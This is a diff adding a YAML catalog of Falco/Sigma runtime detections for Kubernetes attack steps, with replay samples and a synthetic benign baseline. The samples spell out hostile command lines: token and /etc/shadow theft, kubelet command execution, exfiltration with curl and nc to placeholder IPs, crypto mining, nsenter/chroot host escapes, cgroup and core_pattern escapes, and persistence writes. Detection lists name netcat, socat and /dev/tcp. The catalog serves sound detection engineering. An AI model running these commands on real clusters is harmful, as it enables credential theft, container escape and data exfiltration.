@@ -1,0 +1,1094 @@
+# Runtime catalog: detections for engine actions that the Kubernetes audit log
+# cannot see.
+#
+# Fields are Falco field names (fields.Runtime). Each entry is keyed by the
+# engine action name and holds:
+#   detection   Sigma detection items and condition (logsource product linux,
+#               service falco, category below). Compiled to Falco rules and to
+#               SIEM queries over forwarded Falco alerts.
+#   tetragon    kernel hooks a Tetragon TracingPolicy needs so the same
+#               behaviour produces events (process execution needs none).
+#   attack      replay variants: how real tooling performs the step. A variant
+#               the rule misses is kept on purpose; it shows up as a finding.
+# The benign section is one synthetic day of normal cluster runtime activity:
+# kind noise is unrelated activity, kind lookalike is a legitimate person or
+# tool doing the same technique (never tuned away).
+format: kubeseek.runtime-catalog.v1
+catalog_version: runtime.v1
+
+actions:
+  read_provided_token:
+    title: Service Account Token Read by Shell Tool in Container
+    level: medium
+    category: file_access
+    attack_tags: [attack.credential-access, attack.t1552.001, attack.t1528]
+    detection:
+      sel_open:
+        evt.type: [open, openat, openat2]
+        evt.is_open_read: true
+      sel_token:
+        fd.name|startswith:
+          - /var/run/secrets/kubernetes.io/serviceaccount/
+          - /run/secrets/kubernetes.io/serviceaccount/
+          - /var/run/secrets/eks.amazonaws.com/serviceaccount/
+          - /var/run/secrets/tokens/
+      sel_tool:
+        proc.name: [cat, head, tail, less, more, base64, xxd, od, strings, grep, egrep, awk, sed, cut, tr, cp, tar, jq, python, python3, perl, ruby, node, php, curl, wget, sh, bash, dash, ash, zsh, busybox]
+      filter_host:
+        container.id: host
+      condition: sel_open and sel_token and sel_tool and not filter_host
+    falsepositives:
+      - Entrypoint scripts that read the token with cat at start-up
+      - Interpreted controllers (Python, Node) that read their own token
+    tetragon:
+      file_read:
+        - /var/run/secrets/kubernetes.io/serviceaccount/
+        - /run/secrets/kubernetes.io/serviceaccount/
+    attack:
+      - name: cat the token in a shell
+        kind: primary
+        fields:
+          evt.type: openat
+          evt.is_open_read: true
+          fd.name: /var/run/secrets/kubernetes.io/serviceaccount/token
+          proc.name: cat
+          proc.exepath: /usr/bin/cat
+          proc.cmdline: cat /var/run/secrets/kubernetes.io/serviceaccount/token
+          proc.pname: sh
+      - name: python reads the token through the /run path
+        kind: variant
+        fields:
+          evt.type: openat
+          evt.is_open_read: true
+          fd.name: /run/secrets/kubernetes.io/serviceaccount/token
+          proc.name: python3
+          proc.exepath: /usr/bin/python3.11
+          proc.cmdline: python3 -c open('/run/secrets/kubernetes.io/serviceaccount/token').read()
+          proc.pname: sh
+      - name: head reads the namespace and CA next to the token
+        kind: variant
+        fields:
+          evt.type: openat
+          evt.is_open_read: true
+          fd.name: /var/run/secrets/kubernetes.io/serviceaccount/ca.crt
+          proc.name: head
+          proc.exepath: /usr/bin/head
+          proc.cmdline: head -c 2000 /var/run/secrets/kubernetes.io/serviceaccount/ca.crt
+          proc.pname: bash
+      - name: token projected to a custom mount path
+        kind: variant
+        fields:
+          evt.type: openat
+          evt.is_open_read: true
+          fd.name: /opt/app/credentials/token
+          proc.name: cat
+          proc.exepath: /usr/bin/cat
+          proc.cmdline: cat /opt/app/credentials/token
+          proc.pname: sh
+
+  use_token_for_api:
+    title: Kubernetes API Contacted by Shell Tool in Container
+    level: medium
+    category: network_connection
+    attack_tags: [attack.credential-access, attack.t1078.001, attack.discovery]
+    detection:
+      sel_conn:
+        evt.type: connect
+        evt.dir: '<'
+        fd.sport: [443, 6443]
+      sel_private:
+        fd.sip|cidr: [10.0.0.0/8, 172.16.0.0/12, 192.168.0.0/16, 100.64.0.0/10]
+      sel_tool:
+        proc.name: [curl, wget, kubectl, python, python3, perl, ruby, node, nc, ncat, socat, openssl, http]
+      filter_host:
+        container.id: host
+      condition: sel_conn and sel_private and sel_tool and not filter_host
+    falsepositives:
+      - CI and GitOps runners that call kubectl from a pod
+      - Applications written in Python or Node that call internal HTTPS services
+    attack:
+      - name: curl with the stolen token to the kubernetes service
+        kind: primary
+        fields:
+          evt.type: connect
+          evt.dir: '<'
+          fd.sip: 10.96.0.1
+          fd.sport: 443
+          fd.l4proto: tcp
+          proc.name: curl
+          proc.exepath: /usr/bin/curl
+          proc.cmdline: curl -sk -H Authorization:Bearer https://10.96.0.1/api/v1/namespaces/kube-system/secrets
+          proc.pname: sh
+      - name: kubectl with the stolen token
+        kind: variant
+        fields:
+          evt.type: connect
+          evt.dir: '<'
+          fd.sip: 10.96.0.1
+          fd.sport: 443
+          fd.l4proto: tcp
+          proc.name: kubectl
+          proc.exepath: /tmp/kubectl
+          proc.cmdline: /tmp/kubectl --token=REDACTED get secrets -A
+          proc.pname: sh
+      - name: python client against the API server port directly
+        kind: variant
+        fields:
+          evt.type: connect
+          evt.dir: '<'
+          fd.sip: 172.18.0.2
+          fd.sport: 6443
+          fd.l4proto: tcp
+          proc.name: python3
+          proc.exepath: /usr/bin/python3.11
+          proc.cmdline: python3 /tmp/k.py
+          proc.pname: sh
+      - name: managed control plane reached over its public endpoint
+        kind: variant
+        fields:
+          evt.type: connect
+          evt.dir: '<'
+          fd.sip: 198.51.100.24
+          fd.sport: 443
+          fd.l4proto: tcp
+          proc.name: curl
+          proc.exepath: /usr/bin/curl
+          proc.cmdline: curl -s https://ABCDEF.gr7.eu-west-1.eks.amazonaws.com/api
+          proc.pname: sh
+
+  read_host_file:
+    title: Sensitive Host File Read Through a Host Mount
+    level: high
+    category: file_access
+    attack_tags: [attack.credential-access, attack.t1552.001, attack.privilege-escalation, attack.t1611]
+    detection:
+      sel_open:
+        evt.type: [open, openat, openat2]
+        evt.is_open_read: true
+      sel_mount:
+        fd.name|startswith: [/host/, /hostfs/, /rootfs/, /node/, /host-root/, /mnt/host/]
+      sel_sensitive:
+        fd.name|endswith:
+          - /etc/shadow
+          - /etc/gshadow
+          - /etc/kubernetes/admin.conf
+          - /etc/kubernetes/super-admin.conf
+          - /etc/kubernetes/kubelet.conf
+          - /etc/kubernetes/controller-manager.conf
+          - /etc/kubernetes/scheduler.conf
+          - /etc/kubernetes/pki/ca.key
+          - /etc/kubernetes/pki/sa.key
+          - /etc/kubernetes/pki/apiserver.key
+          - /etc/kubernetes/pki/etcd/ca.key
+          - /var/lib/kubelet/kubeconfig
+          - /var/lib/kubelet/pki/kubelet-client-current.pem
+          - /var/lib/kubelet/pki/kubelet.key
+          - /etc/rancher/k3s/k3s.yaml
+          - /root/.kube/config
+          - /root/.ssh/id_rsa
+          - /root/.ssh/id_ed25519
+      sel_pod_token:
+        fd.name|contains: /var/lib/kubelet/pods/
+        fd.name|endswith: /token
+      filter_host:
+        container.id: host
+      condition: sel_open and sel_mount and (sel_sensitive or sel_pod_token) and not filter_host
+    falsepositives:
+      - CIS benchmark scanners (kube-bench) that read control-plane configuration
+    tetragon:
+      file_read:
+        - /host/etc/
+        - /host/var/lib/kubelet/
+        - /host/root/
+        - /hostfs/etc/
+        - /rootfs/etc/
+    attack:
+      - name: cat the node's shadow file
+        kind: primary
+        fields:
+          evt.type: openat
+          evt.is_open_read: true
+          fd.name: /host/etc/shadow
+          proc.name: cat
+          proc.exepath: /usr/bin/cat
+          proc.cmdline: cat /host/etc/shadow
+          proc.pname: sh
+      - name: copy the kubelet client certificate
+        kind: variant
+        fields:
+          evt.type: openat
+          evt.is_open_read: true
+          fd.name: /rootfs/var/lib/kubelet/pki/kubelet-client-current.pem
+          proc.name: cp
+          proc.exepath: /usr/bin/cp
+          proc.cmdline: cp /rootfs/var/lib/kubelet/pki/kubelet-client-current.pem /tmp/
+          proc.pname: sh
+      - name: harvest other pods' tokens from the kubelet directory
+        kind: variant
+        fields:
+          evt.type: openat
+          evt.is_open_read: true
+          fd.name: /host/var/lib/kubelet/pods/5f1e2c3a/volumes/kubernetes.io~projected/kube-api-access-x7k2p/token
+          proc.name: cat
+          proc.exepath: /usr/bin/cat
+          proc.cmdline: cat /host/var/lib/kubelet/pods/5f1e2c3a/volumes/kubernetes.io~projected/kube-api-access-x7k2p/token
+          proc.pname: xargs
+      - name: host mounted at an unusual path
+        kind: variant
+        fields:
+          evt.type: openat
+          evt.is_open_read: true
+          fd.name: /data/node/etc/shadow
+          proc.name: cat
+          proc.exepath: /usr/bin/cat
+          proc.cmdline: cat /data/node/etc/shadow
+          proc.pname: sh
+
+  run_via_anonymous_kubelet:
+    title: Kubelet API Contacted by Shell Tool in Container
+    level: high
+    category: network_connection
+    attack_tags: [attack.execution, attack.t1609, attack.lateral-movement]
+    detection:
+      sel_conn:
+        evt.type: connect
+        evt.dir: '<'
+        fd.sport: 10250
+      sel_tool:
+        proc.name: [curl, wget, python, python3, perl, nc, ncat, socat, openssl, kubeletctl, http]
+      filter_host:
+        container.id: host
+      condition: sel_conn and sel_tool and not filter_host
+    falsepositives:
+      - Engineers probing kubelet health by hand from a debug pod
+    tetragon:
+      connect_ports: [10250]
+    attack:
+      - name: curl POST /run on the kubelet
+        kind: primary
+        fields:
+          evt.type: connect
+          evt.dir: '<'
+          fd.sip: 10.0.3.21
+          fd.sport: 10250
+          fd.l4proto: tcp
+          proc.name: curl
+          proc.exepath: /usr/bin/curl
+          proc.cmdline: curl -sk -XPOST https://10.0.3.21:10250/run/default/web/web -d cmd=id
+          proc.pname: sh
+      - name: kubeletctl scan and exec
+        kind: variant
+        fields:
+          evt.type: connect
+          evt.dir: '<'
+          fd.sip: 10.0.3.22
+          fd.sport: 10250
+          fd.l4proto: tcp
+          proc.name: kubeletctl
+          proc.exepath: /tmp/kubeletctl
+          proc.cmdline: /tmp/kubeletctl exec id -p web -c web --server 10.0.3.22
+          proc.pname: sh
+
+  export_read_data:
+    title: Data Sent to a Public Address by a Transfer Tool in Container
+    level: medium
+    category: network_connection
+    attack_tags: [attack.exfiltration, attack.t1048, attack.t1567]
+    detection:
+      sel_conn:
+        evt.type: connect
+        evt.dir: '<'
+      sel_tool:
+        proc.name: [curl, wget, nc, ncat, socat, scp, sftp, rsync, ftp, tftp, rclone, aws, gsutil, az, python, python3, perl, ruby, php]
+      filter_private:
+        fd.sip|cidr: [10.0.0.0/8, 172.16.0.0/12, 192.168.0.0/16, 127.0.0.0/8, 100.64.0.0/10, 169.254.0.0/16]
+      filter_host:
+        container.id: host
+      condition: sel_conn and sel_tool and not filter_private and not filter_host
+    falsepositives:
+      - Applications that call public APIs with curl or an interpreter
+      - Uptime and webhook checkers
+    attack:
+      - name: curl uploads the data
+        kind: primary
+        fields:
+          evt.type: connect
+          evt.dir: '<'
+          fd.sip: 203.0.113.10
+          fd.sport: 443
+          fd.l4proto: tcp
+          proc.name: curl
+          proc.exepath: /usr/bin/curl
+          proc.cmdline: curl -s -T /tmp/out.tgz https://203.0.113.10/u
+          proc.pname: sh
+      - name: netcat to a listener
+        kind: variant
+        fields:
+          evt.type: connect
+          evt.dir: '<'
+          fd.sip: 198.51.100.7
+          fd.sport: 4444
+          fd.l4proto: tcp
+          proc.name: nc
+          proc.exepath: /usr/bin/nc
+          proc.cmdline: nc 198.51.100.7 4444
+          proc.pname: sh
+      - name: rclone to object storage
+        kind: variant
+        fields:
+          evt.type: connect
+          evt.dir: '<'
+          fd.sip: 203.0.113.77
+          fd.sport: 443
+          fd.l4proto: tcp
+          proc.name: rclone
+          proc.exepath: /tmp/rclone
+          proc.cmdline: /tmp/rclone copy /tmp/dump remote:bucket
+          proc.pname: sh
+
+  consume_node_resources:
+    title: Cryptocurrency Miner Activity in Container
+    level: high
+    category: process_creation
+    attack_tags: [attack.impact, attack.t1496]
+    detection:
+      sel_exec:
+        evt.type: [execve, execveat]
+        proc.name: [xmrig, xmr-stak, minerd, cpuminer, cpuminer-multi, t-rex, ethminer, nbminer, lolminer, phoenixminer, nanominer, gminer, ccminer, cgminer, bfgminer]
+      sel_stratum:
+        evt.type: [execve, execveat]
+        proc.cmdline|contains: ['stratum+tcp://', 'stratum+ssl://', 'stratum2+tcp://']
+      sel_pool:
+        evt.type: connect
+        evt.dir: '<'
+        fd.sport: [3333, 3334, 3357, 4444, 5555, 5556, 5588, 5730, 6099, 6666, 7777, 7778, 8333, 9999, 14433, 14444, 45560, 45700]
+      filter_private:
+        fd.sip|cidr: [10.0.0.0/8, 172.16.0.0/12, 192.168.0.0/16, 127.0.0.0/8, 100.64.0.0/10]
+      filter_host:
+        container.id: host
+      condition: (sel_exec or sel_stratum or (sel_pool and not filter_private)) and not filter_host
+    falsepositives:
+      - Services that legitimately talk to public endpoints on mining-pool ports
+    tetragon:
+      connect_ports: [3333, 4444, 5555, 7777, 14444, 45700]
+    attack:
+      - name: xmrig started
+        kind: primary
+        fields:
+          evt.type: execve
+          proc.name: xmrig
+          proc.exepath: /tmp/.x/xmrig
+          proc.cmdline: xmrig -o pool.example:443 -u wallet --donate-level 0
+          proc.pname: sh
+      - name: renamed miner with a stratum URL
+        kind: variant
+        fields:
+          evt.type: execve
+          proc.name: kworkerd
+          proc.exepath: /tmp/.k/kworkerd
+          proc.cmdline: kworkerd -o stratum+tcp://203.0.113.50:3333 -u wallet
+          proc.pname: sh
+      - name: renamed miner connects to a pool port
+        kind: variant
+        fields:
+          evt.type: connect
+          evt.dir: '<'
+          fd.sip: 203.0.113.50
+          fd.sport: 3333
+          fd.l4proto: tcp
+          proc.name: kworkerd
+          proc.exepath: /tmp/.k/kworkerd
+          proc.cmdline: kworkerd -c /tmp/.k/c.json
+          proc.pname: sh
+
+  obtain_host_control:
+    title: Container Process Entered Host Namespaces
+    level: high
+    category: process_creation
+    attack_tags: [attack.privilege-escalation, attack.t1611]
+    detection:
+      sel_exec:
+        evt.type: [execve, execveat]
+      sel_nsenter:
+        proc.name: nsenter
+        proc.cmdline|contains: [' -t 1 ', ' -t 1', ' --target 1', ' --target=1', ' -t1 ']
+      sel_chroot:
+        proc.name: chroot
+        proc.cmdline|contains: [' /host', ' /rootfs', ' /node', ' /mnt/host']
+      filter_host:
+        container.id: host
+      condition: sel_exec and (sel_nsenter or sel_chroot) and not filter_host
+    falsepositives:
+      - kubectl debug node/... sessions, which chroot into /host by design
+    attack:
+      - name: nsenter into PID 1's namespaces
+        kind: primary
+        fields:
+          evt.type: execve
+          proc.name: nsenter
+          proc.exepath: /usr/bin/nsenter
+          proc.cmdline: nsenter -t 1 -m -u -i -n -p -- bash
+          proc.pname: sh
+      - name: nsenter long options
+        kind: variant
+        fields:
+          evt.type: execve
+          proc.name: nsenter
+          proc.exepath: /usr/bin/nsenter
+          proc.cmdline: nsenter --target 1 --mount --uts --ipc --net --pid sh
+          proc.pname: bash
+      - name: chroot into the host filesystem
+        kind: variant
+        fields:
+          evt.type: execve
+          proc.name: chroot
+          proc.exepath: /usr/sbin/chroot
+          proc.cmdline: chroot /host /bin/bash
+          proc.pname: sh
+
+  verify_scc_host_control:
+    same_as: obtain_host_control
+
+  # A hostPID container reaches the host through PID 1's namespaces: the same
+  # nsenter -t 1 / setns footprint.
+  enter_host_pid_namespace:
+    same_as: obtain_host_control
+
+  write_static_manifest:
+    title: Static Pod Manifest Written from Container
+    level: high
+    category: file_access
+    attack_tags: [attack.persistence, attack.t1543, attack.privilege-escalation, attack.t1611]
+    detection:
+      sel_open:
+        evt.type: [open, openat, openat2, creat]
+        evt.is_open_write: true
+      sel_path:
+        fd.name|contains: /etc/kubernetes/manifests/
+      filter_host:
+        container.id: host
+      condition: sel_open and sel_path and not filter_host
+    tetragon:
+      file_write:
+        - /host/etc/kubernetes/manifests/
+        - /hostfs/etc/kubernetes/manifests/
+        - /rootfs/etc/kubernetes/manifests/
+    attack:
+      - name: shell writes a manifest
+        kind: primary
+        fields:
+          evt.type: openat
+          evt.is_open_write: true
+          fd.name: /host/etc/kubernetes/manifests/kube-proxy-helper.yaml
+          proc.name: sh
+          proc.exepath: /bin/sh
+          proc.cmdline: sh -c cat > /host/etc/kubernetes/manifests/kube-proxy-helper.yaml
+          proc.pname: sh
+      - name: cp drops a manifest
+        kind: variant
+        fields:
+          evt.type: openat
+          evt.is_open_write: true
+          fd.name: /rootfs/etc/kubernetes/manifests/backdoor.yaml
+          proc.name: cp
+          proc.exepath: /usr/bin/cp
+          proc.cmdline: cp /tmp/p.yaml /rootfs/etc/kubernetes/manifests/backdoor.yaml
+          proc.pname: sh
+
+  write_host_file:
+    title: Host Persistence Path Written Through a Host Mount
+    level: high
+    category: file_access
+    attack_tags: [attack.persistence, attack.t1053.003, attack.t1098.004, attack.t1543.002]
+    detection:
+      sel_open:
+        evt.type: [open, openat, openat2, creat]
+        evt.is_open_write: true
+      sel_mount:
+        fd.name|startswith: [/host/, /hostfs/, /rootfs/, /node/, /host-root/, /mnt/host/]
+      sel_persist:
+        fd.name|contains:
+          - /etc/cron
+          - /var/spool/cron/
+          - /etc/systemd/system/
+          - /lib/systemd/system/
+          - /.ssh/authorized_keys
+          - /etc/ld.so.preload
+          - /etc/rc.local
+          - /etc/profile.d/
+          - /etc/sudoers
+          - /etc/kubernetes/manifests/
+      filter_host:
+        container.id: host
+      condition: sel_open and sel_mount and sel_persist and not filter_host
+    falsepositives:
+      - Node configuration DaemonSets that manage systemd drop-ins or cron entries
+    tetragon:
+      file_write:
+        - /host/etc/
+        - /host/root/.ssh/
+        - /hostfs/etc/
+        - /rootfs/etc/
+    attack:
+      - name: append an SSH key for root
+        kind: primary
+        fields:
+          evt.type: openat
+          evt.is_open_write: true
+          fd.name: /host/root/.ssh/authorized_keys
+          proc.name: sh
+          proc.exepath: /bin/sh
+          proc.cmdline: sh -c echo ssh-ed25519 AAAA >> /host/root/.ssh/authorized_keys
+          proc.pname: sh
+      - name: drop a cron job
+        kind: variant
+        fields:
+          evt.type: openat
+          evt.is_open_write: true
+          fd.name: /host/etc/cron.d/update
+          proc.name: tee
+          proc.exepath: /usr/bin/tee
+          proc.cmdline: tee /host/etc/cron.d/update
+          proc.pname: sh
+      - name: install a systemd unit
+        kind: variant
+        fields:
+          evt.type: openat
+          evt.is_open_write: true
+          fd.name: /hostfs/etc/systemd/system/node-helper.service
+          proc.name: cp
+          proc.exepath: /usr/bin/cp
+          proc.cmdline: cp /tmp/u.service /hostfs/etc/systemd/system/node-helper.service
+          proc.pname: sh
+
+  load_kernel_module:
+    title: Kernel Module Loaded from Container
+    level: high
+    category: process_creation
+    attack_tags: [attack.privilege-escalation, attack.persistence, attack.t1547.006]
+    detection:
+      sel_exec:
+        evt.type: [execve, execveat]
+        proc.name: [insmod, modprobe, kmod]
+      sel_syscall:
+        evt.type: [init_module, finit_module]
+      filter_host:
+        container.id: host
+      condition: (sel_exec or sel_syscall) and not filter_host
+    tetragon:
+      syscalls: [sys_init_module, sys_finit_module]
+    attack:
+      - name: insmod a module
+        kind: primary
+        fields:
+          evt.type: execve
+          proc.name: insmod
+          proc.exepath: /usr/sbin/insmod
+          proc.cmdline: insmod /tmp/r.ko
+          proc.pname: sh
+      - name: modprobe from a mounted module tree
+        kind: variant
+        fields:
+          evt.type: execve
+          proc.name: modprobe
+          proc.exepath: /usr/sbin/modprobe
+          proc.cmdline: modprobe -d /tmp/m r
+          proc.pname: bash
+      - name: custom loader calls finit_module directly
+        kind: variant
+        fields:
+          evt.type: finit_module
+          proc.name: loader
+          proc.exepath: /tmp/loader
+          proc.cmdline: /tmp/loader /tmp/r.ko
+          proc.pname: sh
+
+  escape_via_cgroup_v1:
+    title: cgroup release_agent Written from Container
+    level: high
+    category: file_access
+    attack_tags: [attack.privilege-escalation, attack.t1611]
+    detection:
+      sel_open:
+        evt.type: [open, openat, openat2]
+        evt.is_open_write: true
+      sel_path:
+        fd.name|endswith: [/release_agent, /notify_on_release]
+      filter_host:
+        container.id: host
+      condition: sel_open and sel_path and not filter_host
+    tetragon:
+      file_write_suffix: [release_agent, notify_on_release]
+    attack:
+      - name: write the release_agent of a mounted cgroup
+        kind: primary
+        fields:
+          evt.type: openat
+          evt.is_open_write: true
+          fd.name: /tmp/cgrp/release_agent
+          proc.name: sh
+          proc.exepath: /bin/sh
+          proc.cmdline: sh -c echo /cmd > /tmp/cgrp/release_agent
+          proc.pname: sh
+      - name: enable notify_on_release
+        kind: variant
+        fields:
+          evt.type: openat
+          evt.is_open_write: true
+          fd.name: /tmp/cgrp/x/notify_on_release
+          proc.name: sh
+          proc.exepath: /bin/sh
+          proc.cmdline: sh -c echo 1 > /tmp/cgrp/x/notify_on_release
+          proc.pname: sh
+
+  escape_via_core_pattern:
+    title: core_pattern Written from Container
+    level: high
+    category: file_access
+    attack_tags: [attack.privilege-escalation, attack.t1611]
+    detection:
+      sel_open:
+        evt.type: [open, openat, openat2]
+        evt.is_open_write: true
+      sel_path:
+        fd.name|endswith: /proc/sys/kernel/core_pattern
+      filter_host:
+        container.id: host
+      condition: sel_open and sel_path and not filter_host
+    tetragon:
+      file_write_suffix: [core_pattern]
+    attack:
+      - name: pipe core dumps to a payload
+        kind: primary
+        fields:
+          evt.type: openat
+          evt.is_open_write: true
+          fd.name: /proc/sys/kernel/core_pattern
+          proc.name: sh
+          proc.exepath: /bin/sh
+          proc.cmdline: sh -c echo '|/tmp/x' > /proc/sys/kernel/core_pattern
+          proc.pname: sh
+      - name: write through a host /proc mount
+        kind: variant
+        fields:
+          evt.type: openat
+          evt.is_open_write: true
+          fd.name: /host/proc/sys/kernel/core_pattern
+          proc.name: tee
+          proc.exepath: /usr/bin/tee
+          proc.cmdline: tee /host/proc/sys/kernel/core_pattern
+          proc.pname: sh
+
+  ptrace_host_process:
+    title: Process Attached with ptrace in Container
+    level: medium
+    category: syscall
+    attack_tags: [attack.privilege-escalation, attack.defense-evasion, attack.t1055.008]
+    detection:
+      sel_ptrace:
+        evt.type: ptrace
+        evt.dir: '>'
+        evt.arg.request|contains: [PTRACE_ATTACH, PTRACE_SEIZE, PTRACE_POKETEXT, PTRACE_POKEDATA, PTRACE_POKEUSR, PTRACE_SETREGS]
+      filter_host:
+        container.id: host
+      condition: sel_ptrace and not filter_host
+    falsepositives:
+      - strace and gdb in debug containers
+    tetragon:
+      syscalls: [sys_ptrace]
+    attack:
+      - name: gdb attaches to a host-namespace process
+        kind: primary
+        fields:
+          evt.type: ptrace
+          evt.dir: '>'
+          evt.arg.request: PTRACE_ATTACH
+          proc.name: gdb
+          proc.exepath: /usr/bin/gdb
+          proc.cmdline: gdb -p 1 -batch -x /tmp/inject.gdb
+          proc.pname: sh
+      - name: injector writes code into a process
+        kind: variant
+        fields:
+          evt.type: ptrace
+          evt.dir: '>'
+          evt.arg.request: PTRACE_POKETEXT
+          proc.name: python3
+          proc.exepath: /usr/bin/python3.11
+          proc.cmdline: python3 /tmp/inject.py 1
+          proc.pname: sh
+
+  capture_visible_traffic:
+    title: Packet Capture Started in Container
+    level: medium
+    category: process_creation
+    attack_tags: [attack.credential-access, attack.collection, attack.t1040]
+    detection:
+      sel_tool:
+        evt.type: [execve, execveat]
+        proc.name: [tcpdump, tshark, dumpcap, ngrep, tcpflow, termshark, ettercap, bettercap, arpspoof]
+      sel_socket:
+        evt.type: socket
+        evt.arg.domain|contains: AF_PACKET
+      filter_host:
+        container.id: host
+      condition: (sel_tool or sel_socket) and not filter_host
+    falsepositives:
+      - tcpdump in netshoot-style debug containers
+      - Network agents (MetalLB speaker, kube-vip) that use packet sockets
+    attack:
+      - name: tcpdump on all interfaces
+        kind: primary
+        fields:
+          evt.type: execve
+          proc.name: tcpdump
+          proc.exepath: /usr/bin/tcpdump
+          proc.cmdline: tcpdump -i any -w /tmp/c.pcap port 80
+          proc.pname: sh
+      - name: scapy opens a packet socket
+        kind: variant
+        fields:
+          evt.type: socket
+          evt.arg.domain: AF_PACKET
+          proc.name: python3
+          proc.exepath: /usr/bin/python3.11
+          proc.cmdline: python3 /tmp/sniff.py
+          proc.pname: sh
+
+  discover_internal_targets:
+    title: Network Scanner Run in Container
+    level: medium
+    category: process_creation
+    attack_tags: [attack.discovery, attack.t1046]
+    detection:
+      sel_exec:
+        evt.type: [execve, execveat]
+      sel_scanner:
+        proc.name: [nmap, masscan, zmap, rustscan, naabu, unicornscan, fping, arp-scan, nbtscan]
+      sel_nc_scan:
+        proc.name: [nc, ncat, netcat]
+        proc.cmdline|contains: [' -z', ' -vz', ' -zv']
+      sel_devtcp:
+        proc.cmdline|contains: [/dev/tcp/, /dev/udp/]
+      sel_bash_connect:
+        evt.type: connect
+        evt.dir: '<'
+        proc.name: bash
+      filter_host:
+        container.id: host
+      condition: ((sel_exec and (sel_scanner or sel_nc_scan or sel_devtcp)) or sel_bash_connect) and not filter_host
+    falsepositives:
+      - Readiness and init scripts that wait for a port with nc -z
+    attack:
+      - name: nmap sweep of the pod network
+        kind: primary
+        fields:
+          evt.type: execve
+          proc.name: nmap
+          proc.exepath: /usr/bin/nmap
+          proc.cmdline: nmap -sT -p 443,6443,10250,2379 10.244.0.0/16
+          proc.pname: sh
+      - name: netcat port scan
+        kind: variant
+        fields:
+          evt.type: execve
+          proc.name: nc
+          proc.exepath: /usr/bin/nc
+          proc.cmdline: nc -zv 10.96.0.10 1-1024
+          proc.pname: sh
+      - name: bash /dev/tcp loop
+        kind: variant
+        fields:
+          evt.type: execve
+          proc.name: bash
+          proc.exepath: /bin/bash
+          proc.cmdline: bash -c for p in 22 80 443; do echo > /dev/tcp/10.96.0.1/$p; done
+          proc.pname: sh
+      - name: interactive bash probes a port with /dev/tcp
+        kind: variant
+        fields:
+          evt.type: connect
+          evt.dir: '<'
+          fd.sip: 10.96.0.10
+          fd.sport: 53
+          fd.l4proto: tcp
+          proc.name: bash
+          proc.exepath: /bin/bash
+          proc.cmdline: bash
+          proc.pname: sh
+      - name: python socket sweep
+        kind: variant
+        fields:
+          evt.type: connect
+          evt.dir: '<'
+          fd.sip: 10.244.1.17
+          fd.sport: 2379
+          fd.l4proto: tcp
+          proc.name: python3
+          proc.exepath: /usr/bin/python3.11
+          proc.cmdline: python3 /tmp/sweep.py 10.244.0.0/16
+          proc.pname: sh
+
+  build_and_run_local_image:
+    title: Container Runtime Socket Used from Container
+    level: high
+    category: network_connection
+    attack_tags: [attack.execution, attack.t1610, attack.privilege-escalation, attack.t1611]
+    detection:
+      sel_conn:
+        evt.type: connect
+        evt.dir: '<'
+        fd.name|endswith: [/containerd.sock, /docker.sock, /crio.sock, /podman.sock, /buildkitd.sock]
+      filter_host:
+        container.id: host
+      condition: sel_conn and not filter_host
+    falsepositives:
+      - Monitoring agents that read container metadata from the runtime socket
+      - Docker-in-docker CI builds that mount the host socket
+    attack:
+      - name: ctr runs a local image
+        kind: primary
+        fields:
+          evt.type: connect
+          evt.dir: '<'
+          fd.name: /host/run/containerd/containerd.sock
+          proc.name: ctr
+          proc.exepath: /tmp/ctr
+          proc.cmdline: /tmp/ctr --address /host/run/containerd/containerd.sock run --privileged local/x x
+          proc.pname: sh
+      - name: docker CLI against the mounted socket
+        kind: variant
+        fields:
+          evt.type: connect
+          evt.dir: '<'
+          fd.name: /var/run/docker.sock
+          proc.name: docker
+          proc.exepath: /usr/local/bin/docker
+          proc.cmdline: docker run --privileged --pid=host -v /:/h local/x
+          proc.pname: sh
+
+# Engine actions with no runtime footprint of their own.
+not_observable:
+  run_static_pod: The kubelet starts static pods itself; detect the manifest write (write_static_manifest) and the mirror pod that a node identity creates.
+  mutate_admission_request: The mutation happens inside the webhook server; detect the webhook configuration change (control_webhook).
+  connect_internal_service: Service-to-service traffic needs network flow logs or a service mesh.
+  reduce_service_availability: Availability attacks show up in metrics, not as a single runtime event.
+  reach_exposed_service: The client is outside the cluster; its connection to an exposed Service shows up in load balancer, ingress or flow logs, not as a container process event.
+  controller_sends_to_address: The controller's outbound call is its own process doing its normal job (no shell tool); detect the custom resource create that asked for it.
+  controller_writes_back: The controller writes back through the API as part of a normal reconcile; detect the custom resource create that asked for it.
+
+benign:
+  - name: controllers read their own token
+    kind: noise
+    per_day: 2880
+    fields:
+      evt.type: openat
+      evt.is_open_read: true
+      fd.name: /var/run/secrets/kubernetes.io/serviceaccount/token
+      proc.name: [manager, coredns, kube-state-metrics, cert-manager-controller, argocd-application-controller, external-secrets, prometheus, cluster-autoscaler]
+      container.image.repository: [registry.example/platform/operator, registry.k8s.io/coredns/coredns, registry.k8s.io/kube-state-metrics/kube-state-metrics, quay.io/jetstack/cert-manager-controller, quay.io/argoproj/argocd, ghcr.io/external-secrets/external-secrets, quay.io/prometheus/prometheus, registry.k8s.io/autoscaling/cluster-autoscaler]
+  - name: Python operator reads its token
+    kind: noise
+    per_day: 288
+    fields:
+      evt.type: openat
+      evt.is_open_read: true
+      fd.name: /var/run/secrets/kubernetes.io/serviceaccount/token
+      proc.name: python3
+      container.image.repository: registry.example/platform/kopf-operator
+  - name: init script cats the token for a sidecar
+    kind: noise
+    per_day: 48
+    fields:
+      evt.type: openat
+      evt.is_open_read: true
+      fd.name: /var/run/secrets/kubernetes.io/serviceaccount/token
+      proc.name: cat
+      proc.pname: sh
+      container.image.repository: registry.example/platform/vault-init
+  - name: engineer reads a token while debugging
+    kind: lookalike
+    per_day: 3
+    fields:
+      evt.type: openat
+      evt.is_open_read: true
+      fd.name: /var/run/secrets/kubernetes.io/serviceaccount/token
+      proc.name: cat
+      proc.pname: bash
+      container.image.repository: [registry.example/shop/cart, registry.example/shop/search, nicolaka/netshoot]
+  - name: operators call the API server
+    kind: noise
+    per_day: 5000
+    fields:
+      evt.type: connect
+      evt.dir: '<'
+      fd.sip: 10.96.0.1
+      fd.sport: 443
+      fd.l4proto: tcp
+      proc.name: [manager, argocd-application-controller, cert-manager-controller, external-secrets]
+      container.image.repository: [registry.example/platform/operator, quay.io/argoproj/argocd, quay.io/jetstack/cert-manager-controller, ghcr.io/external-secrets/external-secrets]
+  - name: CI deploy job runs kubectl
+    kind: noise
+    per_day: 120
+    fields:
+      evt.type: connect
+      evt.dir: '<'
+      fd.sip: 10.96.0.1
+      fd.sport: 443
+      fd.l4proto: tcp
+      proc.name: kubectl
